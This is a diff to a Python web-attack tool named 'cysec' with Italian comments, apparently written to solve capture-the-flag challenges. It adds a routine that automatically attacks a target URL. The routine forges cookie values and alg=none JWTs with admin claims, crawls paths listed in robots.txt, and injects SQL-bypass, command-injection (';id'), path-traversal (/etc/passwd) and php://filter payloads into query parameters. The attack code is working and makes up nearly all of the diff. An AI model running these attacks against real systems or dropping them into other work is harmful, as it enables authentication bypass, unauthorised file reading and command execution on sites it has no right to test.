@@ -6,7 +6,9 @@ Zero installazione: SOLO libreria standard Python 3 (gia' presente su Debian 13)
 Uso:
     ./cysec                      menu (tool raggruppati per categoria, con 'quando usarlo')
     ./cysec <url>                analisi guidata: ricognizione + DIAGNOSI (ti dice la
-                                 vulnerabilita' probabile e quale tool usare) + menu
+                                 vulnerabilita' probabile) + TENTATIVI AUTOMATICI
+                                 (robots/path, cookie forge, JWT none, redirect,
+                                 injection) + menu per i passi manuali
     ./cysec <tool> <url> [...]   esecuzione diretta di un singolo tool
 
 Dal menu di analisi puoi salvare 'solve.sh': lo script bash con i comandi fatti,
@@ -145,6 +147,138 @@ def _diagnosi(url, s, h, b):
         sugg.append("poco di evidente: prova 'spider' (link nascosti) e robots.txt dal menu.")
     for x in dict.fromkeys(sugg):  # dedup mantenendo l'ordine
         print(f"  * {x}")
+
+
+def _cookie_header(repl_name=None, repl_val=None):
+    """Stringa Cookie con tutti i cookie correnti, uno eventualmente sostituito."""
+    return "; ".join(f"{c.name}={repl_val if c.name == repl_name else c.value}"
+                     for c in _cj)
+
+
+def _forge_variants(val):
+    """Valori 'elevati' per un cookie, sia in chiaro sia in base64."""
+    subs = [("false", "true"), ("False", "True"), ("0", "1"),
+            ("guest", "admin"), ("user", "admin"), ("utente", "admin")]
+    out = []
+    for a, bb in subs:
+        if a in val:
+            out.append(val.replace(a, bb))
+    try:
+        dec = b64d(val).decode("utf-8")
+    except Exception:
+        dec = ""
+    if dec and dec.isprintable():
+        for a, bb in subs:
+            if a in dec:
+                out.append(base64.b64encode(dec.replace(a, bb).encode()).decode())
+    return list(dict.fromkeys(out))
+
+
+INJ_PAYLOADS = [
+    "' OR '1'='1", "' OR 1=1-- -", "admin'-- -",       # SQLi bypass
+    ";id", "|id",                                        # command injection
+    "../../../../../../../../etc/passwd",                # path traversal
+    "php://filter/convert.base64-encode/resource=index.php",
+]
+
+
+def _auto_solve(url, s, h, b):
+    """Dopo la diagnosi, PROVA da solo gli attacchi ovvi e riporta le flag."""
+    print("-- Tentativi automatici --")
+    hdr = " ".join(f"{k}: {v}" for k, v in h.items())
+    got = set(FLAG_RE.findall(b)) | set(FLAG_RE.findall(hdr))
+    base = url if url.endswith("/") else url + "/"
+
+    def grab(text, label):
+        for x in set(FLAG_RE.findall(text)) - got:
+            print(f"  [FLAG] {x}   (via {label})")
+            got.add(x)
+
+    # 1) robots.txt + path elencati
+    rs, _, rb, _ = http(urllib.parse.urljoin(base, "robots.txt"), note="robots.txt")
+    if rs and rs not in (404, None):
+        grab(rb, "robots.txt")
+        for p in re.findall(r'(?im)^\s*(?:Disallow|Allow|Sitemap)\s*:\s*(\S+)', rb):
+            _, _, pb, _ = http(urllib.parse.urljoin(base, p), note=f"path da robots: {p}")
+            grab(pb, f"path {p}")
+
+    # 2) cookie forgiati (false->true, user->admin, anche base64)
+    for c in list(_cj):
+        if got:
+            break
+        for nv in _forge_variants(c.value or ""):
+            ck = _cookie_header(c.name, nv)
+            _, ch, cb, _ = http(base, headers={"Cookie": ck},
+                                note=f"cookie forgiato: {c.name}={nv}")
+            grab(cb + " " + " ".join(f"{k}: {v}" for k, v in ch.items()),
+                 f"cookie {c.name}={nv}")
+            if got:
+                break
+
+    # 3) JWT alg=none con claim elevati
+    for c in list(_cj):
+        if got:
+            break
+        v = c.value or ""
+        if v.startswith("eyJ") and v.count(".") >= 2:
+            try:
+                payload = json.loads(b64d(v.split(".")[1]))
+            except Exception:
+                continue
+            for k in list(payload):
+                if k in ("admin", "isAdmin", "is_admin"):
+                    payload[k] = True
+                elif k in ("role", "user", "sub"):
+                    payload[k] = "admin"
+            forged = (_b64url(b'{"alg":"none","typ":"JWT"}') + "."
+                      + _b64url(json.dumps(payload, separators=(",", ":")).encode()) + ".")
+            _, _, jb, _ = http(base, headers={"Cookie": _cookie_header(c.name, forged)},
+                               note=f"JWT alg=none forgiato: {c.name}")
+            grab(jb, f"jwt none {c.name}")
+
+    # 4) segui i redirect
+    if (s and 300 <= s < 400) or "Location" in h:
+        u = url
+        for _ in range(10):
+            try:
+                req = urllib.request.Request(u, headers={"User-Agent": "cysec"})
+                try:
+                    r = _NOREDIR.open(req, timeout=15)
+                    code, hh, bb = r.status, r.headers, r.read().decode("utf-8", "replace")
+                except urllib.error.HTTPError as e:
+                    code, hh, bb = e.code, e.headers, e.read().decode("utf-8", "replace")
+            except Exception:
+                break
+            grab(bb + " " + str(hh), f"redirect {u}")
+            loc = hh.get("Location")
+            if 300 <= code < 400 and loc:
+                u = urllib.parse.urljoin(u, loc)
+                continue
+            break
+
+    # 5) injection sui parametri della query
+    q = urllib.parse.urlsplit(url).query
+    if q and not got:
+        params = urllib.parse.parse_qsl(q)
+        for i, (k, _v) in enumerate(params):
+            for pay in INJ_PAYLOADS:
+                np = params.copy()
+                np[i] = (k, pay)
+                u = url.split("?")[0] + "?" + urllib.parse.urlencode(np)
+                _, _, pb, _ = http(u, note=f"injection {k}={pay[:22]}")
+                if "root:" in pb and ":0:0:" in pb:
+                    print(f"  [!] {k}={pay}  -> sembra /etc/passwd (file disclosure)")
+                grab(pb, f"inj {k}")
+                if got:
+                    break
+            if got:
+                break
+
+    if got:
+        print(f"\n  ==> {len(got)} flag trovate in automatico.")
+    else:
+        print("  nessuna flag dai tentativi automatici: usa il menu per i passi manuali")
+    return got
 
 
 def _robots(base):
@@ -846,6 +980,8 @@ def t_auto(url=None):
 
     print()
     _diagnosi(url, s, h, b)
+    print()
+    _auto_solve(url, s, h, b)
 
     # (etichetta, azione). Le prime sono viste sui dati gia' raccolti,
     # le ultime lanciano i tool mirati che fanno nuove richieste.
